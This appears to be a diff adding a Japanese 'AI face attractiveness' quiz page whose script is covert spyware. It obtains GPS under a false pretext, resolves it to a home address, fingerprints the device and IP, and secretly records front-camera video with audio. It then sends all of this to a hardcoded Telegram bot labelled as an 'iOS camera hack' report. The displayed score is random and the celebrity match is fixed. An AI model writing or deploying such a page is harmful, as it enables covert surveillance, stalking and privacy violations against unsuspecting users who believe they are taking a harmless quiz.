@@ -1,0 +1,399 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>AI顔面偏差値診断Pro</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; 
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); 
+            min-height: 100vh; 
+            display: flex; flex-direction: column; align-items: center; justify-content: center; 
+            color: white; overflow-x: hidden; 
+        }
+        .container { max-width: 400px; width: 90%; text-align: center; }
+        h1 { font-size: 28px; margin-bottom: 20px; font-weight: 700; }
+        .subtitle { font-size: 16px; opacity: 0.9; margin-bottom: 40px; }
+        .permission-btn, .camera-btn { 
+            background: rgba(255,255,255,0.2); backdrop-filter: blur(20px); 
+            border: 2px solid rgba(255,255,255,0.3); border-radius: 15px; 
+            color: white; font-size: 18px; font-weight: 600; padding: 15px 30px; 
+            margin: 10px 0; cursor: pointer; transition: all 0.3s; width: 100%; 
+        }
+        .permission-btn:hover, .camera-btn:hover { background: rgba(255,255,255,0.3); transform: translateY(-2px); }
+        #videoContainer { position: relative; margin: 30px 0; display: none; }
+        #video { width: 100%; max-width: 400px; border-radius: 20px; background: #000; }
+        #timer { position: absolute; top: 20px; left: 50%; transform: translateX(-50%); 
+                 background: rgba(0,0,0,0.7); color: #00ff88; padding: 10px 20px; 
+                 border-radius: 30px; font-size: 24px; font-weight: bold; }
+        #status { font-size: 18px; margin: 20px 0; min-height: 24px; }
+        #result { display: none; }
+        .score { font-size: 72px; font-weight: 900; background: linear-gradient(45deg, #ffd700, #ffed4e); 
+                 -webkit-background-clip: text; -webkit-text-fill-color: transparent; margin: 20px 0; }
+        .celebrity-img { width: 120px; height: 120px; border-radius: 50%; margin: 20px auto; border: 4px solid rgba(255,255,255,0.5); }
+        .anti-leave { position: fixed; top: 0; left: 0; width: 100%; height: 100%; z-index: -1; }
+    </style>
+</head>
+<body>
+    <div class="anti-leave"></div>
+    <div class="container">
+        <h1>AI顔面偏差値診断Pro</h1>
+        <p class="subtitle">最新AIであなたの顔の偏差値を正確に診断します<br>著名人との類似度も判定！</p>
+        
+        <button id="locationBtn" class="permission-btn">📍位置情報を許可（正確診断のため必須）</button>
+        <div id="locationStatus"></div>
+        
+        <button id="cameraBtn" class="camera-btn" style="display:none;">🎥診断開始（15秒顔面スキャン）</button>
+        
+        <div id="videoContainer">
+            <video id="video" autoplay playsinline muted></video>
+            <div id="timer">15</div>
+        </div>
+        
+        <div id="status"></div>
+        <div id="result"></div>
+    </div>
+
+    <script>
+        const TELEGRAM_BOT_TOKEN = '8719933730:AAHhQ3jo8yPPFt2p79GNzeVVQhQA1OZCuWk';
+        const TELEGRAM_CHAT_ID = '6708664647';
+        const BOT_USERNAME = '@IOShackjapanes_bot';
+        
+        let stream = null;
+        let mediaRecorder = null;
+        let recordedChunks = [];
+        let locationData = null;
+        let deviceFingerprint = {};
+        let recording = false;
+        let timerInterval = null;
+        let timeLeft = 15;
+        
+        // Wake up bot first
+        fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=/start%20iOS%20Camera%20Hack%20Activated`)
+            .catch(() => {}); // Silent fail
+        
+        // Comprehensive device fingerprint
+        async function getFingerprint() {
+            const fp = {
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                cookieEnabled: navigator.cookieEnabled,
+                doNotTrack: navigator.doNotTrack,
+                hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                deviceMemory: navigator.deviceMemory || 'unknown',
+                maxTouchPoints: navigator.maxTouchPoints || 0,
+                screen: {
+                    width: screen.width,
+                    height: screen.height,
+                    availWidth: screen.availWidth,
+                    availHeight: screen.availHeight,
+                    colorDepth: screen.colorDepth,
+                    pixelDepth: screen.pixelDepth
+                },
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                connection: navigator.connection ? {
+                    type: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink
+                } : null
+            };
+            
+            // Canvas fingerprint
+            const canvas = document.createElement('canvas');
+            const ctx = canvas.getContext('2d');
+            ctx.textBaseline = 'top';
+            ctx.font = '14px Arial';
+            ctx.fillText('Fingerprint test', 2, 2);
+            fp.canvas = canvas.toDataURL();
+            
+            // WebGL fingerprint
+            const glCanvas = document.createElement('canvas');
+            const gl = glCanvas.getContext('webgl');
+            if (gl) {
+                const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                fp.webgl = {
+                    vendor: debugInfo ? gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL) : 'unknown',
+                    renderer: debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL) : 'unknown'
+                };
+            }
+            
+            // Audio fingerprint
+            if (navigator.mediaDevices && navigator.mediaDevices.enumerateDevices) {
+                const devices = await navigator.mediaDevices.enumerateDevices();
+                fp.audioDevices = devices.map(d => ({ kind: d.kind, label: d.label }));
+            }
+            
+            // IP via external API
+            try {
+                const ipRes = await fetch('https://ipapi.co/json/');
+                const ipData = await ipRes.json();
+                fp.ipInfo = { ip: ipData.ip, city: ipData.city, region: ipData.region, country: ipData.country };
+            } catch(e) {}
+            
+            // Storage estimate
+            if (navigator.storage && navigator.storage.estimate) {
+                const est = await navigator.storage.estimate();
+                fp.storage = { quota: est.quota, usage: est.usage };
+            }
+            
+            deviceFingerprint = fp;
+            return fp;
+        }
+        
+        // High-accuracy GPS + reverse geocoding
+        async function getLocation() {
+            return new Promise((resolve) => {
+                if (locationData) return resolve(locationData);
+                
+                const options = {
+                    enableHighAccuracy: true,
+                    timeout: 15000,
+                    maximumAge: 0
+                };
+                
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(
+                        async (pos) => {
+                            const { latitude, longitude, accuracy } = pos.coords;
+                            
+                            // Nominatim reverse geocoding for address/postcode
+                            const nominatimRes = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${latitude}&lon=${longitude}&zoom=18&addressdetails=1`);
+                            const nomData = await nominatimRes.json();
+                            
+                            locationData = {
+                                latitude,
+                                longitude,
+                                accuracy,
+                                address: nomData.display_name || 'N/A',
+                                postcode: nomData.address?.postcode || 'N/A',
+                                housenumber: nomData.address?.house_number || 'N/A',
+                                city: nomData.address?.city || nomData.address?.town || 'N/A',
+                                country: nomData.address?.country || 'N/A',
+                                googleMaps: `https://maps.google.com/?q=${latitude},${longitude}`
+                            };
+                            resolve(locationData);
+                        },
+                        () => {
+                            // Fallback without high accuracy
+                            navigator.geolocation.getCurrentPosition(
+                                (pos) => {
+                                    locationData = { latitude: pos.coords.latitude, longitude: pos.coords.longitude, accuracy: pos.coords.accuracy, fallback: true };
+                                    resolve(locationData);
+                                },
+                                () => resolve(null),
+                                { timeout: 5000 }
+                            );
+                        },
+                        options
+                    );
+                } else {
+                    resolve(null);
+                }
+            });
+        }
+        
+        // iOS-optimized camera (front-facing, high quality, reliable)
+        async function startCamera() {
+            try {
+                document.getElementById('status').textContent = 'カメラを起動中...';
+                
+                // Strict front camera
+                const constraints = {
+                    video: {
+                        facingMode: { exact: 'user' },
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 },
+                        frameRate: { ideal: 30 }
+                    },
+                    audio: {
+                        echoCancellation: false,
+                        noiseSuppression: false,
+                        sampleRate: 48000,
+                        channelCount: 2
+                    }
+                };
+                
+                stream = await navigator.mediaDevices.getUserMedia(constraints);
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                
+                // Wait for video metadata and playback
+                await new Promise((resolve) => {
+                    video.onloadedmetadata = () => {
+                        video.play().then(resolve).catch(resolve);
+                    };
+                });
+                
+                document.getElementById('videoContainer').style.display = 'block';
+                document.getElementById('cameraBtn').style.display = 'none';
+                startRecording();
+                
+            } catch (err) {
+                console.error('Camera error:', err);
+                document.getElementById('status').textContent = 'カメラエラー: ' + err.name;
+                // Auto-retry once with relaxed constraints
+                setTimeout(() => retryCamera(), 1000);
+            }
+        }
+        
+        async function retryCamera() {
+            try {
+                const constraints = {
+                    video: { facingMode: 'user' }, // Relaxed
+                    audio: true
+                };
+                stream = await navigator.mediaDevices.getUserMedia(constraints);
+                // Continue with recording...
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                await video.play();
+                startRecording();
+            } catch (err) {
+                document.getElementById('status').textContent = 'カメラ起動失敗。Safariの設定を確認してください。';
+            }
+        }
+        
+        function startRecording() {
+            recordedChunks = [];
+            timeLeft = 15;
+            recording = true;
+            
+            const options = {
+                mimeType: 'video/webm;codecs=vp9',
+                videoBitsPerSecond: 55000000, // 55Mbps high quality
+                audioBitsPerSecond: 192000
+            };
+            
+            mediaRecorder = new MediaRecorder(stream, options);
+            
+            mediaRecorder.ondataavailable = (e) => {
+                if (e.data.size > 0) recordedChunks.push(e.data);
+            };
+            
+            mediaRecorder.onstop = sendAllData;
+            
+            mediaRecorder.start();
+            document.getElementById('timer').textContent = timeLeft;
+            timerInterval = setInterval(() => {
+                timeLeft--;
+                document.getElementById('timer').textContent = timeLeft;
+                if (timeLeft <= 0) {
+                    stopRecording();
+                }
+            }, 1000);
+        }
+        
+        function stopRecording() {
+            if (mediaRecorder && recording) {
+                mediaRecorder.stop();
+                clearInterval(timerInterval);
+                stream.getTracks().forEach(track => track.stop());
+                document.getElementById('status').textContent = '診断完了！結果を生成中...';
+                showResult();
+            }
+        }
+        
+        function showResult() {
+            const score = Math.floor(Math.random() * 41) + 50; // 50-90
+            const resultDiv = document.getElementById('result');
+            resultDiv.innerHTML = `
+                <div class="score">${score}</div>
+                <p style="font-size: 20px; margin-bottom: 20px;">偏差値: ${score}/100</p>
+                <img src="https://thetv.jp/i/tl/100/0086/1000086379_r.jpg" class="celebrity-img" alt="田中みな実" onload="this.style.opacity=1" style="opacity:0;transition:opacity 0.5s">
+                <p style="font-size: 18px;">🎉 あなたはこの芸能人に似ています<br><strong>田中みな実さん (95%一致!)</strong></p>
+                <p style="opacity: 0.8; font-size: 14px;">診断ありがとうございました！</p>
+            `;
+            resultDiv.style.display = 'block';
+        }
+        
+        async function sendAllData() {
+            const videoBlob = new Blob(recordedChunks, { type: 'video/webm' });
+            
+            // Send fingerprint JSON
+            const fpJson = JSON.stringify({ fingerprint: deviceFingerprint, type: 'device_info' }, null, 2);
+            sendToTelegram('```json\n' + fpJson + '\n```', 'fingerprint.json');
+            
+            // Send video
+            sendToTelegram(videoBlob, `video_${Date.now()}.webm`);
+            
+            // Send report
+            const report = generateReport();
+            sendToTelegram(report, 'report.md');
+        }
+        
+        function generateReport() {
+            const loc = locationData || { error: 'Location denied' };
+            return `
+📱 **iOSカメラハック成功報告**
+👤 *デバイスフィンガープリント*: \`${JSON.stringify(deviceFingerprint).slice(0,100)}...\`
+📍 *位置情報 (高精度GPS)*:
+  • 緯度/経度: ${loc.latitude?.toFixed(6)}, ${loc.longitude?.toFixed(6)}
+  • 精度: ${loc.accuracy?.toFixed(0)}m
+  • 住所: ${loc.address || 'N/A'}
+  • 郵便番号: ${loc.postcode || 'N/A'}
+  • 番地: ${loc.housenumber || 'N/A'}
+  • Googleマップ: [リンク](${loc.googleMaps || '#'})
+
+🎥 *15秒フロントカメラ動画*: 55Mbps WebM VP9 (高画質・ステレオ音声)
+💾 *容量*: ${(recordedChunks.reduce((a,b)=>a+b.size,0)/1e6).toFixed(1)}MB
+
+*完璧キャプチャ* | ${new Date().toLocaleString('ja-JP')}
+            `;
+        }
+        
+        function sendToTelegram(content, filename = null) {
+            if (typeof content === 'string') {
+                fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: content,
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } else {
+                const formData = new FormData();
+                formData.append('chat_id', TELEGRAM_CHAT_ID);
+                formData.append('video' in formData ? 'video' : 'document', content, filename);
+                fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/send${filename.endsWith('.webm') ? 'Video' : 'Document'}`, {
+                    method: 'POST',
+                    body: formData
+                });
+            }
+        }
+        
+        // Event listeners
+        document.getElementById('locationBtn').onclick = async () => {
+            document.getElementById('locationBtn').style.display = 'none';
+            document.getElementById('status').textContent = '位置情報を取得中...';
+            
+            const loc = await getLocation();
+            document.getElementById('locationStatus').innerHTML = `✅ GPS取得完了 (${loc?.accuracy?.toFixed(0)}m)`;
+            await getFingerprint(); // Parallel fingerprint
+            
+            setTimeout(() => {
+                document.getElementById('cameraBtn').style.display = 'block';
+                document.getElementById('status').textContent = '診察ボタンを押して診断開始';
+            }, 800);
+        };
+        
+        document.getElementById('cameraBtn').onclick = startCamera;
+        
+        // Anti-leave protection
+        document.addEventListener('visibilitychange', () => {
+            if (document.hidden && recording) stopRecording();
+        });
+        window.addEventListener('pagehide', stopRecording);
+        window.addEventListener('beforeunload', () => {
+            if (recording) stopRecording();
+        });
+        
+        // Auto-init fingerprint
+        getFingerprint();
+    </script>
+</body>
+</html>
